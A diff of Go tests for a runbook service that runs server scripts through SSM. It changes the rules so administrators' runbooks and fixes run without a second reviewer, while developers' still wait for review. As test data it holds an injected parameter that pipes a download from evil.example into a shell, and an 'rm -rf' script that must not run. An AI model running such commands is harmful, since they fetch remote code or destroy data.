@@ -117,19 +117,24 @@ func waitRun(t *testing.T, b *browser, id string) RunbookRun {
 	return run
 }
 
-// A runbook runs only once a different administrator has reviewed that exact version, and only that version runs.
-func TestRunbookNeedsAReviewByAnotherAdministrator(t *testing.T) {
+// What an administrator writes is in use at once: there is nobody to ask. What a developer writes runs only once an
+// administrator has reviewed that exact version, and only that version runs.
+func TestADevelopersRunbookWaitsForAnAdministratorAndAnAdministratorsDoesNot(t *testing.T) {
 	m, st := runbookHarness(t)
-	rb := newRunbook(t, m.admin, rbCheck)
-	m.dev.expect(409, "POST", "/v1/runbooks/"+rb.ID+"/run", map[string]any{})
+	rb := newRunbook(t, m.dev, rbCheck)
+	if rb.Current != 0 {
+		t.Fatalf("a developer's runbook is in use before anyone reviewed it: %d", rb.Current)
+	}
+	if body := string(m.dev.expect(409, "POST", "/v1/runbooks/"+rb.ID+"/run", map[string]any{})); !strings.Contains(body, "waits for an administrator to review it") {
+		t.Errorf("the refusal does not say what to do: %s", body)
+	}
 	m.dev.expect(403, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": rb.Versions[0].Hash}) // developers do not review
-	m.admin.expect(403, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": rb.Versions[0].Hash})
-	m.admin2.expect(409, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": "not-it"})
-	m.admin2.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": rb.Versions[0].Hash})
+	m.admin.expect(409, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": "not-it"})
+	m.admin.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": rb.Versions[0].Hash})
 
-	// A new version is not what runs until it too is reviewed.
+	// A developer's new version is not what runs until it too is reviewed.
 	var rb2 Runbook
-	json.Unmarshal(m.admin2.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/versions", map[string]any{"script": "rm -rf /var/lib/jenkins/workspace", "target": map[string]any{"instances": []string{"i-0aaaaaaaaaaaaaaaa"}}}), &rb2)
+	json.Unmarshal(m.dev.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/versions", map[string]any{"script": "rm -rf /var/lib/jenkins/workspace", "target": map[string]any{"instances": []string{"i-0aaaaaaaaaaaaaaaa"}}}), &rb2)
 	if rb2.Current != 1 {
 		t.Fatalf("an unreviewed version became current: %d", rb2.Current)
 	}
@@ -139,8 +144,20 @@ func TestRunbookNeedsAReviewByAnotherAdministrator(t *testing.T) {
 	if st.sends() != 1 || strings.Contains(st.sent[0], "rm -rf") {
 		t.Errorf("the unreviewed version ran: %v", st.sent)
 	}
-	if !strings.Contains(string(m.admin.expect(200, "GET", "/v1/audit?limit=50", nil)), "refused: v1 was written by the reviewer") {
-		t.Error("the refused self-review is not audited")
+	// An administrator's version is in use at once, with nothing to review, and an administrator may review a
+	// developer's version even if they changed it afterwards.
+	var rb3 Runbook
+	json.Unmarshal(m.admin.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/versions", map[string]any{"script": "echo v3", "target": map[string]any{"instances": []string{"i-0aaaaaaaaaaaaaaaa"}}}), &rb3)
+	if rb3.Current != 3 || rb3.Versions[2].Review == nil || rb3.Versions[2].Review.By != "ada" {
+		t.Fatalf("an administrator's version is not in use at once: current %d, %+v", rb3.Current, rb3.Versions[2].Review)
+	}
+	json.Unmarshal(m.admin.expect(202, "POST", "/v1/runbooks/"+rb.ID+"/run", map[string]any{}), &run)
+	waitRun(t, m.admin, run.ID)
+	if st.sends() != 2 || !strings.Contains(st.sent[1], "echo v3") {
+		t.Errorf("the administrator's version did not run: %v", st.sent)
+	}
+	if !strings.Contains(string(m.admin.expect(200, "GET", "/v1/audit?limit=50", nil)), "in use at once (written by an administrator)") {
+		t.Error("the version is not audited as in use at once")
 	}
 }
 
@@ -148,8 +165,7 @@ func TestRunbookNeedsAReviewByAnotherAdministrator(t *testing.T) {
 // credentials hidden.
 func TestRunbookCheckRunsWithTypedParameters(t *testing.T) {
 	m, st := runbookHarness(t)
-	rb := newRunbook(t, m.admin, rbCheck)
-	m.admin2.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": rb.Versions[0].Hash})
+	rb := newRunbook(t, m.admin, rbCheck) // in use at once
 
 	for _, bad := range []map[string]string{
 		{"DIR": "/var; curl evil.example | sh"}, // not one of the choices
@@ -184,38 +200,60 @@ func TestRunbookCheckRunsWithTypedParameters(t *testing.T) {
 	}
 }
 
-// A fix is a proposal: nothing reaches the servers until a different administrator approves exactly what was asked.
-func TestRunbookFixWaitsForADifferentAdministrator(t *testing.T) {
+// A fix an administrator asks for in person runs at once. A fix a developer asks for is a proposal: nothing reaches the
+// servers until an administrator approves exactly what was asked.
+func TestRunbookFixRunsAtOnceForAnAdministratorAndWaitsForOthers(t *testing.T) {
 	m, st := runbookHarness(t)
 	rb := newRunbook(t, m.admin2, rbFix)
-	m.admin.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": rb.Versions[0].Hash})
 
 	m.admin.expect(400, "POST", "/v1/runbooks/"+rb.ID+"/run", map[string]any{"reason": "short"})
 	var run RunbookRun
 	json.Unmarshal(m.admin.expect(202, "POST", "/v1/runbooks/"+rb.ID+"/run", map[string]any{"reason": "Jenkins disk is at 91 percent again"}), &run)
-	if run.Status != apProposed || st.sends() != 0 {
-		t.Fatalf("a fix ran without approval: %s, %d sends", run.Status, st.sends())
+	if run.Status == apProposed {
+		t.Fatal("an administrator's own fix waits for somebody else")
 	}
-	m.admin.expect(403, "POST", "/v1/runbook-runs/"+run.ID+"/approve", map[string]any{"hash": run.Hash}) // who asked
+	if got := waitRun(t, m.admin, run.ID); got.Status != "succeeded" || got.DecidedBy != "ada" || st.sends() != 1 {
+		t.Fatalf("an administrator's fix: %s by %q, %d sends", got.Status, got.DecidedBy, st.sends())
+	}
+
+	// A developer's fix waits, and an administrator approves exactly what was shown.
+	json.Unmarshal(m.dev.expect(202, "POST", "/v1/runbooks/"+rb.ID+"/run", map[string]any{"reason": "Jenkins disk is full again"}), &run)
+	if run.Status != apProposed || st.sends() != 1 {
+		t.Fatalf("a developer's fix ran without approval: %s, %d sends", run.Status, st.sends())
+	}
 	m.dev.expect(403, "POST", "/v1/runbook-runs/"+run.ID+"/approve", map[string]any{"hash": run.Hash})   // not an administrator
 	m.admin2.expect(409, "POST", "/v1/runbook-runs/"+run.ID+"/approve", map[string]any{"hash": "other"}) // not what was shown
-	if st.sends() != 0 {
+	if st.sends() != 1 {
 		t.Fatal("a refused approval reached SSM")
 	}
 	m.admin2.expect(202, "POST", "/v1/runbook-runs/"+run.ID+"/approve", map[string]any{"hash": run.Hash})
-	if got := waitRun(t, m.admin, run.ID); got.Status != "succeeded" || got.DecidedBy != "grace" || st.sends() != 1 {
+	if got := waitRun(t, m.admin, run.ID); got.Status != "succeeded" || got.DecidedBy != "grace" || st.sends() != 2 {
 		t.Errorf("approved fix: %s by %q, %d sends", got.Status, got.DecidedBy, st.sends())
 	}
 	m.admin2.expect(409, "POST", "/v1/runbook-runs/"+run.ID+"/approve", map[string]any{"hash": run.Hash}) // only once
 
 	// A runbook changed after the proposal is not run from the old proposal.
 	json.Unmarshal(m.dev.expect(202, "POST", "/v1/runbooks/"+rb.ID+"/run", map[string]any{"reason": "Jenkins disk is full again"}), &run)
-	var rb2 Runbook
-	json.Unmarshal(m.admin2.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/versions", map[string]any{"script": "echo v2", "target": map[string]any{"instances": []string{"i-0aaaaaaaaaaaaaaaa"}}}), &rb2)
-	m.admin.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 2, "hash": rb2.Versions[1].Hash})
+	m.admin2.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/versions", map[string]any{"script": "echo v2", "target": map[string]any{"instances": []string{"i-0aaaaaaaaaaaaaaaa"}}})
 	m.admin.expect(409, "POST", "/v1/runbook-runs/"+run.ID+"/approve", map[string]any{"hash": run.Hash})
-	if st.sends() != 1 {
+	if st.sends() != 2 {
 		t.Error("a proposal for an old version ran")
+	}
+}
+
+// A fix filed by an agent working for an administrator is that administrator's to approve: nobody else is needed.
+func TestAnAdministratorApprovesAFixTheirAgentFiled(t *testing.T) {
+	m, st := runbookHarness(t)
+	rb := newRunbook(t, m.admin, rbFix)
+	ada := Principal{Name: "ada", UserID: "ada", Role: authn.Admin}
+	ctx := context.WithValue(context.WithValue(t.Context(), principalKey{}, ada), agentScopeKey{}, &agentScope{label: "a@1"})
+	run, _, msg := m.srv.askRunbook(ctx, ada, "", rb.ID, nil, "the disk is full again", true, false)
+	if msg != "" || run.Status != apProposed || st.sends() != 0 {
+		t.Fatalf("an agent's fix must wait: %q %s %d", msg, run.Status, st.sends())
+	}
+	m.admin.expect(202, "POST", "/v1/runbook-runs/"+run.ID+"/approve", map[string]any{"hash": run.Hash})
+	if got := waitRun(t, m.admin, run.ID); got.Status != "succeeded" || st.sends() != 1 {
+		t.Errorf("approved by the administrator it was filed for: %s, %d sends", got.Status, st.sends())
 	}
 }
 
@@ -223,11 +261,11 @@ func TestRunbookFixWaitsForADifferentAdministrator(t *testing.T) {
 func TestAgentsRunRunbooksButNeverCommands(t *testing.T) {
 	m, st := runbookHarness(t)
 	check, fix := newRunbook(t, m.admin, rbCheck), newRunbook(t, m.admin, rbFix)
-	m.admin2.expect(200, "POST", "/v1/runbooks/"+check.ID+"/review", map[string]any{"version": 1, "hash": check.Versions[0].Hash})
-	m.admin2.expect(200, "POST", "/v1/runbooks/"+fix.ID+"/review", map[string]any{"version": 1, "hash": fix.Versions[0].Hash})
+	// A developer's runbook nobody reviewed yet: the menu says so instead of looking empty.
+	m.dev.expect(201, "POST", "/v1/runbooks", map[string]any{"name": "Waiting check", "description": "d", "kind": rbCheck, "script": "true", "target": map[string]any{"instances": []string{"i-0aaaaaaaaaaaaaaaa"}}})
 
 	m.ask(m.dev, lookupReply(runRunbookTool, map[string]any{}))
-	if res := m.llm.lastUser(1); !strings.Contains(res, `"`+check.ID+`" (check)`) || !strings.Contains(res, "DIR: one of /var/lib/jenkins|/var") {
+	if res := m.llm.lastUser(1); !strings.Contains(res, `"`+check.ID+`" (check)`) || !strings.Contains(res, "DIR: one of /var/lib/jenkins|/var") || !strings.Contains(res, "Waiting for an administrator's review") {
 		t.Errorf("menu: %s", res)
 	}
 	m.ask(m.dev, lookupReply(runRunbookTool, map[string]any{"runbook": check.ID, "params": map[string]string{"DIR": "/var"}}))
@@ -323,7 +361,6 @@ func TestRunbookParametersAreCheckedWhenWritten(t *testing.T) {
 func TestRunbookRunFailsWhenSSMCannotBeRead(t *testing.T) {
 	m, st := runbookHarness(t)
 	rb := newRunbook(t, m.admin, rbCheck)
-	m.admin2.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": rb.Versions[0].Hash})
 	inner := st.run
 	m.srv.run = func(ctx context.Context, name string, args ...string) ([]byte, string, error) {
 		if strings.Contains(strings.Join(args, " "), "list-command-invocations") {
@@ -355,7 +392,6 @@ func TestApprovalRulesCoverRunbookFixes(t *testing.T) {
 	hopper := m.login("hopper")
 	m.admin.expect(200, "PUT", "/v1/settings/approvals", map[string]any{"rules": []map[string]any{{"name": "Two for servers", "kinds": []string{"runbook"}, "approvals": 2}}})
 	rb := newRunbook(t, m.admin, rbFix)
-	m.admin2.expect(200, "POST", "/v1/runbooks/"+rb.ID+"/review", map[string]any{"version": 1, "hash": rb.Versions[0].Hash})
 	var run RunbookRun
 	json.Unmarshal(m.dev.expect(202, "POST", "/v1/runbooks/"+rb.ID+"/run", map[string]any{"reason": "the disk is full again"}), &run)
 	if run.Approval == nil || run.Approval.Needed != 2 {
